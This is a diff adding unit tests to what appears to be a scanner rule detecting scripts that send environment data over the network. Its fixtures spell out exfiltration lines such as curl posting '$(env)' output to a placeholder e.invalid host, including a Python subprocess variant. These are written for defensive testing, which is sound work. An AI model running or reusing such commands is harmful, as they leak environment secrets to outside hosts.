@@ -177,6 +177,34 @@ class TestUndecidedFlow(TriageGate1Case):
                 self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
                                  [(False, "high", True)])
 
+    def test_the_end_of_a_command_substitution_ends_the_network_call(self) -> None:
+        cases = {
+            "app/status.sh": ("printf \"%s\\n\" $(curl -fsS https://status.example.invalid/health) "
+                              "\"$(printenv | wc -l)\"\n"),
+            "app/nested.sh": "echo $(echo $(curl -fsS https://e.invalid/health)) $(env | wc -l)\n",
+            "app/subshell.sh": "( curl -fsS https://e.invalid/health ) > out.txt \"$(printenv | wc -l)\"\n",
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
+                                 [(False, "high", True)])
+
+    def test_an_open_substitution_at_the_end_of_the_line_stays_in_the_network_call(self) -> None:
+        cases = {
+            "app/open_env.sh": ("curl -fsS https://e.invalid/health $(printf \"%s\" \"$(printenv | wc -l)\"\n"
+                                "true)\n", [True]),
+            "app/open_plain.sh": ("printenv > local-env.txt\n"
+                                  "curl -fsS https://e.invalid/health $(printf \"%s\" ok\ntrue)\n", [False]),
+        }
+        for rel, (text, malicious) in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([f["malicious"] for f in findings], malicious)
+                self.assertEqual([f["requires_ack"] for f in findings], [not m for m in malicious])
+
     def test_a_value_inside_the_network_call_stays_malicious(self) -> None:
         cases = {
             "app/py_nested.py": ("import os\nimport requests\n\n"
@@ -186,6 +214,10 @@ class TestUndecidedFlow(TriageGate1Case):
             "app/quoted_paren.sh": "curl -d \"a(b\" -d \"$(env)\" \"https://e.invalid/x&y\"\n",
             "app/py_shell.py": ("import os\nimport subprocess\n\n"
                                 "subprocess.run(\"curl -d \\\"$(env)\\\" https://e.invalid\", shell=True)\n"),
+            "app/in_substitution.sh": "echo $(curl -d \"$(env)\" https://e.invalid) $(date)\n",
+            "app/escaped_paren.sh": "curl -H x\\) -d \"$(env)\" https://e.invalid\n",
+            "app/escaped_semicolon.sh": "curl -H x\\;y -d \"$(env)\" https://e.invalid\n",
+            "app/escaped_pipe.sh": "curl -H x\\|y -d \"$(env)\" https://e.invalid\n",
         }
         for rel, text in cases.items():
             with self.subTest(rel):
